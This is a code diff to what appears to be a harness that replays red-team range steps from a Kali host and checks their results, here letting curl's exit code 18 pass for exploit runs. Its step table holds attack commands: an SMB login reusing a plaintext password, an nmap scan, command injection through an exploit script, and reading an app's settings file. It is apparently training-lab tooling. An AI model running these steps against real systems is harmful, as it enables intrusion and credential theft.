@@ -41,7 +41,7 @@ STEPS: dict[str, list[tuple]] = {
         ("kali", "password reuse", "nxc smb DC01 -u it-admin -p Football1"),
     ],
     "red-team-range": [
-        ("kali", "scan", "nmap -Pn --open fw01 web01 db01 DC01"),
+        ("kali", "scan", "nmap -Pn --open fw01 web01 db01"),
         ("kali", "the script for the hole", "cat shop.py"),
         ("kali", "run a command on the web server", "python3 shop.py 'id; hostname'"),
         ("kali", "read the settings", "python3 shop.py 'cat /opt/shop/db.properties'"),
@@ -115,7 +115,10 @@ def follow(slug: str, on, records, addresses: dict[str, str]) -> None:
             print(f"CHECK {host}: {title} took too long", flush=True)
             continue
         records.save(host, f"follow {title}", command, done.stdout)
-        print("followed" if done.returncode == 0 else f"CHECK exit {done.returncode}", f"{host}: {title}", "" if done.returncode == 0 else done.stdout[-600:], flush=True)
+        # The hole writes the command's output into a page that announced another length, so curl always
+        # ends with 18 (transfer cut short) although all of the output is there.
+        fine = done.returncode == 0 or (done.returncode == 18 and command.startswith("python3 shop.py "))
+        print("followed" if fine else f"CHECK exit {done.returncode}", f"{host}: {title}", "" if fine else done.stdout[-600:], flush=True)
         for name, pattern in (keep[0] if keep else {}).items():
             if found := re.search(pattern, done.stdout):
                 kept[name] = found[0]
